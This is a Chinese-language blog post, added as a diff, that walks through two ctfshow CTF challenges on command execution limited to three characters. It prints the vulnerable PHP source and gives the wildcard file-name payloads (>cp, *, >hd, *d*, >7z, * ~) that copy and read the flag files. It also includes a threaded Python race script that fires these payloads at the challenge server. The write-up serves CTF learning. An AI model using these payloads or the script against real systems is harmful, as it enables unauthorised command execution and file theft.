@@ -1,0 +1,41 @@
+{
+  "title": "ctfshow三字符RCE",
+  "date": "2025-08-31T10:43:16+08:00",
+  "lastmod": "2025-08-31T10:43:16+08:00",
+  "draft": false,
+  "url": "/2025/08/31/ctfshow三字符rce/",
+  "wordpress_id": 670,
+  "wordpress_source": "https://sun1028.top/2025/08/31/ctfshow%e4%b8%89%e5%ad%97%e7%ac%a6rce/",
+  "description": "极限命令执行6 题目源码 <?phperror_reporting(0);if (isset($_POS […]",
+  "categories": [
+    "Web"
+  ],
+  "tags": []
+}
+
+<h1 class="wp-block-heading">极限命令执行6</h1>
+<p class="wp-block-paragraph">题目源码</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>error_reporting(0);<br/>if (isset($_POST['ctf_show'])) {<br/>    $ctfshow = $_POST['ctf_show'];<br/>    if (is_string($ctfshow) &amp;&amp; strlen($ctfshow) &lt;= 3) {<br/>        sleep(1);<br/>        system($ctfshow);<br/>    }<br/>}else{<br/>    highlight_file(__FILE__);<br/>}<br/>?&gt;</pre>
+<p class="wp-block-paragraph">单纯的三字符RCE挑战，<code>ls</code>看到目录下有<code>flag.php</code>和<code>index.php</code></p>
+<p class="wp-block-paragraph">注意这里<code>*</code>默认的是<code>flag.php</code></p>
+<p class="wp-block-paragraph">可以通过<code>&gt;</code>写入命令，，所以<code>a-f</code>开头的命令可以操作<code>flag.php</code>和<code>index.php</code>其中命令开头为<code>g-i</code>的命令可以操作<code>index.php</code></p>
+<p class="wp-block-paragraph">所以思路是，将flag写入到<code>index.php</code>中，然后再去读取<code>index.php</code>，因为最终要读<code>index.php</code>，所以要求我们的命令要大于f小于i，其中<code>hd</code>就可以用来读取文件</p>
+<pre class="wp-block-preformatted">&gt;cp<br/>*<br/>&gt;hd<br/>*d*</pre>
+<p class="wp-block-paragraph">其中<code>*</code>，Linux会把第一个列出的文件名当做命令，剩下的文件名当做参数</p>
+<p class="wp-block-paragraph">这边我利用虚拟机进行演示</p>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/08/image-20250831093657544.png"><img alt="" class="wp-image-671" data-original="/wp-content/uploads/2025/08/image-20250831093657544.png" decoding="async" height="726" loading="lazy" sizes="auto, (max-width: 862px) 100vw, 862px" src="/wp-content/uploads/2025/08/image-20250831093657544.png" width="862"/></div></figure>
+<p class="wp-block-paragraph">可以很清晰的看到，就不过多解释了</p>
+<p class="wp-block-paragraph">然后利用<code>hd</code>命令，利用<code>*d*</code>精确匹配到<code>hd index.php</code></p>
+<pre class="wp-block-preformatted">import requests<br/>import time<br/>from concurrent.futures import ThreadPoolExecutor, as_completed<br/>​<br/>URL = "http://6fa56959-194e-4280-95f1-c1f2c4abe8ea.challenge.ctf.show/"<br/>​<br/>sess = requests.Session()<br/>​<br/>def send(p):<br/>    try:<br/>        r = sess.post(URL, data={'ctf_show': p}, timeout=2)<br/>        return p, r.text<br/>    except Exception as e:<br/>        return p, f"[ERR] {e}"<br/>​<br/>print(send('&gt;cp'))<br/>​<br/>HIT_MARKS = ('00000000', 'flag{', '&lt;?php')  <br/>ROUNDS = 80<br/>MAX_WORKERS = 36<br/>DELAY_HD = 0.05   <br/>DELAY_READ = 0.05 <br/>​<br/>for round_id in range(ROUNDS):<br/>    with ThreadPoolExecutor(max_workers=MAX_WORKERS) as ex:<br/>        futures = []<br/>        futures.append(ex.submit(send, '*p'))<br/>        time.sleep(DELAY_HD)<br/>        <br/>        futures.append(ex.submit(send, '&gt;hd'))<br/>        time.sleep(DELAY_READ)<br/>        # 读出被覆盖后的 index.php<br/>        futures.append(ex.submit(send, '*d*'))<br/>​<br/>        for f in as_completed(futures):<br/>            p, out = f.result()<br/>            if any(m in out for m in HIT_MARKS):<br/>                print(f"\n[HIT] payload={p}\n{out}")<br/>                raise SystemExit<br/>​<br/>    time.sleep(0.05)<br/>​<br/>print("未命中")</pre>
+<h1 class="wp-block-heading">极限命令执行7</h1>
+<p class="wp-block-paragraph">题目提示</p>
+<pre class="wp-block-preformatted">提示1：flag在用户家目录里，文件名未知<br/>提示2：可用字符是 数字、字母、特殊符号</pre>
+<p class="wp-block-paragraph">题目源码</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>error_reporting(0);<br/>​<br/>​<br/>#go back home , your flag is not here!<br/>​<br/>if (isset($_POST['ctf_show'])) {<br/>    $ctfshow = $_POST['ctf_show'];<br/>    if (is_string($ctfshow) &amp;&amp; strlen($ctfshow) &lt;= 3) {<br/>        system($ctfshow);<br/>    }<br/>}else{<br/>    highlight_file(__FILE__);<br/>}<br/>?&gt;</pre>
+<p class="wp-block-paragraph">由此可知，flag在<code>/home</code>目录下，但是当前执行目录是<code>/var/www/html</code>利于<code>7z</code>命令压缩文件</p>
+<pre class="wp-block-preformatted">&gt;7z<br/>&gt;a<br/>&gt;b<br/>* ~</pre>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/08/image-20250831104037856-1024x645.png"><img alt="" class="wp-image-672" data-original="/wp-content/uploads/2025/08/image-20250831104037856-1024x645.png" decoding="async" height="645" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/08/image-20250831104037856-1024x645.png" width="1024"/></div></figure>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/08/image-20250831104052885.png"><img alt="" class="wp-image-673" data-original="/wp-content/uploads/2025/08/image-20250831104052885.png" decoding="async" height="140" loading="lazy" sizes="auto, (max-width: 615px) 100vw, 615px" src="/wp-content/uploads/2025/08/image-20250831104052885.png" width="615"/></div></figure>
+<h1 class="wp-block-heading">总结</h1>
+<p class="wp-block-paragraph">题目局限性比较大，条件有些苛刻，不过也是了学到了</p>
+
